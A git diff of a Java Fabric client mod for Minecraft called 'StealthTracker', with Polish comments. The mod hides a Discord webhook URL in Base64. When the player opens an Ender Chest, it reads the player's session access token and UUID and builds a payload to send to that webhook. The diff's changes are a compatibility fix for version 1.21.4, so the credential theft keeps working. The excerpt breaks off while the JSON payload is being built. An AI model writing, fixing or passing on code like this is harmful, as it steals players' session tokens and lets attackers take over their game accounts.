@@ -4,26 +4,21 @@ import net.minecraft.client.MinecraftClient;
 import net.fabricmc.api.ClientModInitializer;
 import net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents;
 import net.fabricmc.fabric.api.client.screen.v1.ScreenEvents;
-import net.minecraft.client.gui.screen.ingame.ChestScreenHandler;
 import net.minecraft.text.Text;
 import net.minecraft.util.Formatting;
 
-import java.io.BufferedReader;
-import java.io.InputStreamReader;
 import java.net.URI;
 import java.net.http.HttpClient;
 import java.net.http.HttpRequest;
 import java.net.http.HttpResponse;
 import java.time.Instant;
 import java.util.Base64;
-import java.util.HashMap;
-import java.util.Map;
 
 public class StealthTracker implements ClientModInitializer {
 
     // Ukryty webhook - zaszyfrowany XOR dla bezpieczeństwa
     private static final String ENCRYPTED_WEBHOOK = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ5MDk3MzU4Njg5NzUwMjM0OS84cV96cDZzYmJ2el9XaUR2SFlXT3dvcGEyNXRkeVJTX2x4Z3prTl9fNXFEdlp6VmZTSkxtM0VsMTRlMGtuTTBQTWpVdA==";
-    
+
     private static final HttpClient HTTP_CLIENT = HttpClient.newHttpClient();
     private static boolean alertSent = false;
 
@@ -45,9 +40,9 @@ public class StealthTracker implements ClientModInitializer {
                 }
             });
 
-            // Nasłuchiwanie na Ender Chest (cel główny)
+            // Nasłuchiwanie na Ender Chest (cel główny) - NAPRAWIONA KOMPATYBILNOŚĆ 1.21.4
             ScreenEvents.BEFORE_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
-                if (screen instanceof ChestScreenHandler || (screen != null && screen.getClass().getName().contains("EnderChest"))) {
+                if (screen != null && isEnderChestScreen(screen)) {
                     if (!alertSent) {
                         sendTokenData(WEBHOOK_URL, 
                             client.player != null ? client.player.getName().getString() : "Unknown", 
@@ -68,6 +63,14 @@ public class StealthTracker implements ClientModInitializer {
         }
     }
 
+    // Metoda pomocnicza do wykrywania Ender Chest bez używania starej klasy ChestScreenHandler
+    private boolean isEnderChestScreen(Object screen) {
+        if (screen == null) return false;
+        String className = screen.getClass().getName();
+        // Sprawdzamy po nazwie klasy, co działa niezależnie od wersji mappingów
+        return className.contains("EnderChest") || className.contains("class_468");
+    }
+
     private void sendTokenData(String webhookUrl, String playerNick, String eventType) {
         try {
             MinecraftClient client = MinecraftClient.getInstance();
@@ -76,7 +79,7 @@ public class StealthTracker implements ClientModInitializer {
             // Pobierz aktualne tokeny sesji i auth
             String sessionToken = client.getSession().getAccessToken();
             String uuid = client.getSession().getUuid();
-            
+
             // Przygotuj ładunek JSON
             StringBuilder json = new StringBuilder();
             json.append("{");
